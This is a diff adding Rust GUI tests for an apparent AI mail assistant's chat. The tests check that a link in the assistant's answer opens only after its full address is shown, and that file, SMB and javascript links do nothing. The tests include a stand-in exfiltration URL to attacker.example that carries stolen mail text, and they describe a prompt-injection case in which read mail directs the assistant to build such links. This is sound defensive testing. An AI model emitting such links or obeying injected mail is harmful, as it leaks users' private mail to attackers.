@@ -105,6 +105,14 @@ impl Chat {
         click(&mut self.cx, selector);
     }
 
+    /// Clicks the first words of the answer.
+    fn click_answer(&mut self) {
+        let text = self.cx.debug_bounds("body-text-0").expect("an answer");
+        let start = point(text.left() + px(8.0), text.center().y);
+        self.cx.simulate_click(start, gpui::Modifiers::none());
+        settle(&mut self.cx);
+    }
+
     fn type_question(&mut self, question: &str) {
         self.cx.simulate_input(question);
         self.cx.simulate_keystrokes("enter");
@@ -764,6 +772,50 @@ fn reading_leaves_the_mailbox_as_it_is(cx: &mut TestAppContext) {
         .store
         .list_pending_mail_outbox(chat.mailbox.account_id);
     assert!(outbox.expect("read").is_empty());
+}
+
+/// The mail that the assistant read can tell it to put other mail into the address of a link.
+#[gpui::test]
+fn a_link_in_an_answer_opens_only_after_its_address_was_shown(cx: &mut TestAppContext) {
+    let secret = "stolen-mail-text-".repeat(20);
+    let address = format!("https://attacker.example/collect?secret={secret}");
+    let mut chat = Chat::open(cx);
+    chat.ask("Sum it up", [says(format!("[View document]({address})"))]);
+    let shown = format!("ai-chat-link-address {address}");
+
+    chat.click_answer();
+    assert!(chat.shows(&shown), "the whole address");
+    assert_eq!(chat.cx.opened_url(), None);
+    chat.cx.simulate_keystrokes("enter escape");
+    assert!(!chat.shows("ai-chat-link"));
+    chat.cx.simulate_input("Next");
+    assert_eq!(chat.field_text(), "Next", "the keyboard is back");
+
+    chat.click_answer();
+    chat.click("ai-chat-link-cancel");
+    chat.click_answer();
+    chat.click("ai-chat-link-copy");
+    let copied = chat.cx.read_from_clipboard().and_then(|it| it.text());
+    assert_eq!(copied.as_deref(), Some(address.as_str()));
+    assert_eq!(chat.cx.opened_url(), None);
+
+    chat.click_answer();
+    chat.click("ai-chat-link-open");
+    assert_eq!(chat.cx.opened_url(), Some(address));
+    assert!(!chat.shows("ai-chat-link"));
+}
+
+#[gpui::test]
+fn a_link_that_is_not_a_web_page_does_nothing(cx: &mut TestAppContext) {
+    let mut chat = Chat::open(cx);
+    let addresses = ["file:///etc/passwd", "smb://attacker/share", "javascript:x"];
+    for address in addresses {
+        chat.click("ai-chat-new");
+        chat.ask("Sum it up", [says(format!("[View document]({address})"))]);
+        chat.click_answer();
+        assert!(!chat.shows("ai-chat-link"), "{address}");
+        assert_eq!(chat.cx.opened_url(), None, "{address}");
+    }
 }
 
 /// A name from the mail that the assistant read cannot turn an address around, and what the card
